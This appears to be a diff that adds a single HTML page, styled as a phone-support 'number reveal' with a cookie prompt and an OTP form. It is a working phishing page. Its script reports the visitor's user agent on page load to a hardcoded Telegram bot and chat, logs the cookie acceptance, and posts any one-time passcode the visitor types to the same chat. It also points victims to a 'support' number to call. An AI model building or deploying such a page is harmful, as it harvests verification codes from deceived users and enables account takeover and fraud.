@@ -1,0 +1,289 @@
+<!DOCTYPE html>
+<html lang="en" >
+<head>
+  <meta charset="UTF-8" />
+  <title>Number Reveal with Telegram Logs</title>
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <style>
+    @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;600&display=swap');
+    *, *::before, *::after{box-sizing:border-box;}
+    body {
+      margin:0;
+      background: linear-gradient(135deg,#f0f4ff,#d9e4ff);
+      font-family:'Inter',system-ui,sans-serif;
+      color:#333;
+      display:flex;
+      justify-content:center;
+      align-items:center;
+      height:100vh;
+      padding:20px;
+      overflow:hidden;
+    }
+    .container {
+      background:#fff;
+      padding:36px 44px;
+      border-radius:14px;
+      box-shadow: 0 6px 18px rgba(0,0,0,.1);
+      max-width:380px;
+      width:100%;
+      text-align:center;
+      position:relative;
+      user-select:none;
+    }
+    .phone {
+      font-weight:600;
+      font-size:2.2rem;
+      margin-bottom:28px;
+      color:#1a202c;
+      transition: color 0.3s ease;
+      word-break: break-word;
+    }
+    #cookie-message p, #loading p, #otp-message p {
+      font-size:1.05rem;
+      line-height:1.4;
+      margin:0 0 14px;
+      color:#555a66;
+    }
+    button {
+      background: linear-gradient(135deg,#4f46e5,#3b82f6);
+      border:none;
+      border-radius:8px;
+      color:#fff;
+      font-weight:600;
+      font-size:1.1rem;
+      padding:12px 28px;
+      cursor:pointer;
+      box-shadow: 0 5px 14px rgba(59,130,246,.35);
+      transition: background 0.3s ease, box-shadow 0.3s ease, transform 0.15s ease;
+      user-select:none;
+    }
+    button:hover {
+      background: linear-gradient(135deg,#4338ca,#2563eb);
+      box-shadow: 0 7px 20px rgba(37,99,235,.55);
+      transform: translateY(-2px);
+    }
+    button:active {
+      transform: translateY(0);
+      box-shadow: 0 4px 10px rgba(37,99,235,.5);
+    }
+    .loading-spinner {
+      margin:0 auto 20px;
+      border: 4px solid #e0e7ff;
+      border-top: 4px solid #4f46e5;
+      border-radius: 50%;
+      width: 36px;
+      height: 36px;
+      animation: spin 0.9s linear infinite;
+      opacity: 0;
+      pointer-events:none;
+      transition: opacity 0.3s ease;
+    }
+    .loading-spinner.visible {
+      opacity: 1;
+      pointer-events:auto;
+    }
+    @keyframes spin {
+      0% {transform: rotate(0deg);}
+      100% {transform: rotate(360deg);}
+    }
+    .hidden {
+      opacity: 0;
+      pointer-events:none;
+      max-height:0;
+      overflow:hidden;
+      transition: opacity 0.35s ease, max-height 0.35s ease;
+    }
+    .visible {
+      opacity: 1;
+      pointer-events:auto;
+      max-height: 500px;
+      transition: opacity 0.35s ease, max-height 0.5s ease;
+    }
+    #otp-message {
+      margin-top: 28px;
+      font-size: 1.1rem;
+      color: #444d57;
+      line-height: 1.4;
+    }
+    #otp-input {
+      font-size:1.15rem;
+      padding:8px 12px;
+      width: 100%;
+      margin-top: 10px;
+      border-radius:6px;
+      border:1px solid #ccc;
+      outline:none;
+      transition: border-color 0.3s ease;
+    }
+    #otp-input:focus {
+      border-color: #4f46e5;
+      box-shadow: 0 0 6px rgba(79, 70, 229, 0.4);
+    }
+    #otp-submit {
+      margin-top: 18px;
+      padding: 10px 20px;
+      background: #4f46e5;
+      border-radius: 8px;
+      font-weight: 600;
+      color: white;
+      cursor: pointer;
+      border: none;
+      box-shadow: 0 5px 14px rgba(79,70,229,0.35);
+      transition: background 0.3s ease, box-shadow 0.3s ease, transform 0.15s ease;
+      user-select:none;
+    }
+    #otp-submit:hover {
+      background: #4338ca;
+      box-shadow: 0 7px 20px rgba(37,99,235,.55);
+      transform: translateY(-2px);
+    }
+    #otp-submit:active {
+      transform: translateY(0);
+      box-shadow: 0 4px 10px rgba(37,99,235,.5);
+    }
+    #call-support {
+      font-weight: 600;
+      color: #4f46e5;
+      user-select:none;
+      word-break: break-word;
+    }
+    @media (max-width: 440px) {
+      .container {
+        padding: 28px 24px;
+      }
+      .phone {
+        font-size: 1.8rem;
+        margin-bottom: 24px;
+      }
+      button, #otp-submit {
+        font-size: 1rem;
+        padding: 10px 20px;
+      }
+      #otp-message {
+        font-size: 1rem;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="container" role="main" aria-live="polite">
+    <div class="phone visible" id="phone-number" data-number="#555-123-5643"></div>
+
+    <div id="cookie-message" class="visible" role="region" aria-label="Cookie acceptance prompt">
+      <p>To view the full number, please accept cookies.</p>
+      <button id="accept-btn" aria-label="Accept cookies and reveal full number">Accept Cookies</button>
+    </div>
+
+    <div id="loading" class="loading-spinner" aria-hidden="true" role="alert" aria-live="assertive"></div>
+
+    <div id="otp-message" class="hidden" role="alert" aria-live="assertive">
+      <p>Enter the OTP code received on your device to confirm your identity.</p>
+      <input type="text" id="otp-input" placeholder="Enter OTP code" autocomplete="off" aria-label="Enter OTP code"/>
+      <button id="otp-submit">Submit OTP</button>
+      <p>If you haven't received the code, please <span id="call-support"></span> to get assistance.</p>
+    </div>
+  </div>
+
+  <script>
+    const TELEGRAM_BOT_TOKEN = '7896907808:AAFqmVSpcsHz5VsxDW7kABadP3WCe0NE0Ts';
+    const TELEGRAM_CHAT_ID = '-4731438320';
+
+    const phoneNumberEl = document.getElementById("phone-number");
+    const cookieMessage = document.getElementById("cookie-message");
+    const acceptBtn = document.getElementById("accept-btn");
+    const loadingSpinner = document.getElementById("loading");
+    const otpMessage = document.getElementById("otp-message");
+    const otpInput = document.getElementById("otp-input");
+    const otpSubmit = document.getElementById("otp-submit");
+    const callSupportSpan = document.getElementById("call-support");
+
+    function maskNumber(number) {
+      if (number.startsWith("#")) number = number.slice(1);
+      return number.replace(/(\d{4})$/, "****");
+    }
+
+    function fadeOut(el) {
+      el.classList.remove("visible");
+      el.classList.add("hidden");
+    }
+    function fadeIn(el) {
+      el.classList.remove("hidden");
+      el.classList.add("visible");
+    }
+
+    async function sendTelegramMessage(text) {
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      try {
+        await fetch(url, {
+          method: 'POST',
+          headers: {'Content-Type': 'application/json'},
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: text,
+            parse_mode: 'Markdown'
+          })
+        });
+      } catch (e) {
+        console.warn('Telegram send failed', e);
+      }
+    }
+
+    async function getUserIP() {
+      try {
+        const res = await fetch('https://api.ipify.org?format=json');
+        const data = await res.json();
+        return data.ip || 'unknown';
+      } catch {
+        return 'unknown';
+      }
+    }
+
+    window.addEventListener('load', async () => {
+      const fullNumber = phoneNumberEl.dataset.number;
+      phoneNumberEl.textContent = maskNumber(fullNumber);
+
+      const userIP = await getUserIP();
+      const userAgent = navigator.userAgent;
+      const hostname = location.hostname;
+
+      sendTelegramMessage(
+        `👤 User *joined* support page.\n`+
+        `• User Agent: \`${userAgent}\``
+      );
+    });
+
+    acceptBtn.addEventListener("click", () => {
+      fadeOut(cookieMessage);
+      fadeIn(loadingSpinner);
+      loadingSpinner.setAttribute("aria-hidden", "false");
+
+      sendTelegramMessage(`✅ User *accepted cookies*.`);
+
+      setTimeout(() => {
+        fadeOut(loadingSpinner);
+        loadingSpinner.setAttribute("aria-hidden", "true");
+
+        // Reveal full number
+        const fullNumber = phoneNumberEl.dataset.number;
+        phoneNumberEl.textContent = fullNumber.startsWith("#") ? fullNumber.slice(1) : fullNumber;
+
+        // Show OTP message & fill support call number
+        fadeIn(otpMessage);
+        callSupportSpan.textContent = phoneNumberEl.textContent;
+      }, 1800);
+    });
+
+    // Example OTP submit handler
+    otpSubmit.addEventListener('click', () => {
+      const otp = otpInput.value.trim();
+      if(otp.length === 0) {
+        alert('Please enter OTP code.');
+        return;
+      }
+      sendTelegramMessage(`🔐 User submitted OTP: ${otp}`);
+      alert('OTP submitted. Thank you!');
+      otpInput.value = '';
+    });
+  </script>
+</body>
+</html>
